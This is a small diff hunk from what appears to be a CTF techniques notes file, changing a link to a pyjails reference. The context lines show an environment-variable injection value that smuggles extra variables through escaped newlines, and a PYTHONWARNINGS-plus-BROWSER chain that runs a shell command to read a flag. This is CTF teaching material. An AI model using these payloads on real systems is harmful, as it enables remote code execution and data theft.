@@ -135,7 +135,7 @@ Escape sequences and newlines in values:
 backup_server=x\'\nEVIL_VAR=malicious_value\n\'
 ```
 Chain with `PYTHONWARNINGS=ignore::antigravity.Foo::0` + `BROWSER=/bin/sh -c "cat /flag" %s` for RCE.
-See ctf-misc/pyjails.md for PYTHONWARNINGS technique details.
+See misc/pyjails.md for PYTHONWARNINGS technique details.
 
 ---
 
